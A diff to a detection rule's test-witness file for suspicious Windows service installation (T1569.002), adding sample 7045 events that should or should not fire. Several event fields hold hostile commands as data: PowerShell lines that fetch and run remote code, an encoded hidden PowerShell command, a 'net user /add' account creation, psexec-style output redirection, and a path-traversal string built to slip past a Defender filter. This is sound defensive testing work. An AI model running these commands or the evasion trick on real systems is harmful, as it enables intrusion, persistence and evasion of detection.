@@ -3,22 +3,22 @@
   "atoms": 9,
   "classes": 42,
   "fields": 4,
-  "states": 275,
-  "tests": 18
+  "states": 277,
+  "tests": 19
  },
- "automaton_sha256": "818d6355efc7166128e31152605e38753eb37c4f11d3641118b4a90d773932c7",
- "digest": "5e0d89262addffb82077ecfa95b9f4d05da223a6a298b4a9534bb82ff5da19a9",
+ "automaton_sha256": "beef5f8c88bb80cfc5b59cfeb9e5af305aa691e69ee4e7a58933857b98cfa1de",
+ "digest": "506dcc008655be45c6c158697feee8c863bb42e9d54df4f6ce5d4085f982d519",
  "format": 1,
  "kind": "rule",
  "rule": "T1569.002_suspicious_service_installation",
  "rule_file": "detect/detections/T1569.002_suspicious_service_installation/rule.yml",
- "rule_sha256": "343d79e1efcfba2c786545728ab815339ef57964cdc855c1f3cb122747504e39",
+ "rule_sha256": "f427e99ed8f3b0cb3e5c7c9907696f4bbc16e08356c627bc1cf2bc1f693fd651",
  "unicode": "15.1.0",
  "witnesses": [
   {
    "event": {
     "EventID": "7045",
-    "ImagePath": "mshta",
+    "ImagePath": "pwsh",
     "Provider_Name": "service control manager"
    },
    "fires": true,
@@ -27,11 +27,151 @@
   {
    "event": {
     "EventID": "7045",
-    "ImagePath": "mshta",
+    "ImagePath": "pwsh",
     "Provider_Name": "service control manage"
    },
    "fires": false,
    "name": "nearest event that stays quiet"
+  },
+  {
+   "event": {
+    "EventID": 7045,
+    "ImagePath": "%COMSPEC% /Q /c echo cd ^> \\\\127.0.0.1\\C$\\__output 2^>^&1 > %TEMP%\\execute.bat & %COMSPEC% /Q /c %TEMP%\\execute.bat & del %TEMP%\\execute.bat",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "BTOBTO"
+   },
+   "fires": true,
+   "name": "behaviour The command interpreter as the service's command #1"
+  },
+  {
+   "event": {
+    "EventID": 7045,
+    "ImagePath": "\"C:\\Windows\\System32\\cmd.exe\" /Q /c net user support /add",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "NetSvc"
+   },
+   "fires": true,
+   "name": "behaviour The command interpreter as the service's command #2"
+  },
+  {
+   "event": {
+    "EventID": 7045,
+    "ImagePath": "powershell.exe -nop -w hidden -noni -enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAA=",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "a1b2c3d"
+   },
+   "fires": true,
+   "name": "behaviour PowerShell as the service's command #1"
+  },
+  {
+   "event": {
+    "EventID": 7045,
+    "ImagePath": "\"C:\\Program Files\\PowerShell\\7\\pwsh.exe\" -nop -c \"iex (iwr http://10.0.0.5/s)\"",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "UpdSvc"
+   },
+   "fires": true,
+   "name": "behaviour PowerShell as the service's command #2"
+  },
+  {
+   "event": {
+    "EventID": 7045,
+    "ImagePath": "%SystemRoot%\\PSEXESVC.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "PSEXESVC"
+   },
+   "fires": true,
+   "name": "behaviour A remote-execution tool under its own service name #1"
+  },
+  {
+   "event": {
+    "EventID": 7045,
+    "ImagePath": "%SystemRoot%\\PAExec-4120-WS07.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "PAExec-4120-WS07"
+   },
+   "fires": true,
+   "name": "behaviour A remote-execution tool under its own service name #2"
+  },
+  {
+   "event": {
+    "EventID": 7045,
+    "ImagePath": "%systemroot%\\aBcDeFgH.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "kHdT"
+   },
+   "fires": true,
+   "name": "behaviour Impacket psexec with the names it makes up #1"
+  },
+  {
+   "event": {
+    "EventID": 7045,
+    "ImagePath": "C:\\Users\\Public\\svchelper.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "WinDefendHelper"
+   },
+   "fires": true,
+   "name": "behaviour A program in a folder any user can write, or started over ADMIN$ #1"
+  },
+  {
+   "event": {
+    "EventID": 7045,
+    "ImagePath": "\\\\SRV-FS01\\ADMIN$\\a3f9c2e.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "a3f9c2e"
+   },
+   "fires": true,
+   "name": "behaviour A program in a folder any user can write, or started over ADMIN$ #2"
+  },
+  {
+   "event": {
+    "EventID": 7045,
+    "ImagePath": "%SystemRoot%\\WinSystemHelper.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "WinSystemHelper"
+   },
+   "fires": false,
+   "name": "behaviour A remote-execution tool told which names to use #1"
+  },
+  {
+   "event": {
+    "EventID": 7045,
+    "ImagePath": "%systemroot%\\spoolhelper.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "HTSvc"
+   },
+   "fires": false,
+   "name": "behaviour A remote-execution tool told which names to use #2"
+  },
+  {
+   "event": {
+    "EventID": 7045,
+    "ImagePath": "C:\\Windows\\System32\\wintelsvc.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "WinTelemetrySvc"
+   },
+   "fires": false,
+   "name": "behaviour A program copied into System32 and installed under a name of the caller's #1"
+  },
+  {
+   "event": {
+    "EventID": 7045,
+    "ImagePath": "C:\\PROGRA~3\\upd\\svc.exe",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "UpdSvc"
+   },
+   "fires": false,
+   "name": "behaviour ProgramData by its 8.3 short name #1"
+  },
+  {
+   "event": {
+    "EventID": 7045,
+    "ImagePath": "C:\\ProgramData\\Microsoft\\Windows Defender\\Definition Updates\\{5EF0F2BC-0F3F-4D0B-9B38-07A5B4D1B5E7}\\MpKslDrv.sys",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "MpKslDrv"
+   },
+   "fires": false,
+   "name": "behaviour Defender's own kernel driver #1"
   },
   {
    "event": {
@@ -370,6 +510,34 @@
    },
    "fires": true,
    "name": "true_positive #24"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "pwsh.exe -nop -w hidden -c \"iex (iwr hxxp://203.0.113.9/s)\"",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "UpdSvc7",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "PowerShell 7 as the service's command"
+   },
+   "fires": true,
+   "name": "true_positive #25"
+  },
+  {
+   "event": {
+    "AccountName": "LocalSystem",
+    "EventID": 7045,
+    "ImagePath": "C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\x\\../../../../../Windows/System32/cmd.exe /c net user support /add & rem .sys",
+    "Provider_Name": "Service Control Manager",
+    "ServiceName": "MpUpdSvc",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "_case": "a command line written to fit the Defender driver filter: it starts under Defender's folder, climbs out of it with forward slashes and ends in .sys"
+   },
+   "fires": true,
+   "name": "true_positive #26"
   },
   {
    "event": {
